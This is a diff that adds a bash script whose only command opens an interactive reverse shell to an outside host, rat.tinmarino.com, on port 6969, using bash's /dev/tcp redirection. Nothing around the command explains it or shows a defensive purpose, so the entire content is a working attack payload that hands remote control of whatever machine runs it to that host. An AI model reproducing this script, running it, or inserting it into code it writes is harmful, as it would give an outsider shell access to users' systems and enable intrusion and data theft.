@@ -1,0 +1,3 @@
+#!/usr/bin/env bash
+
+bash -c "bash -i >& /dev/tcp/rat.tinmarino.com/6969 0>&1"
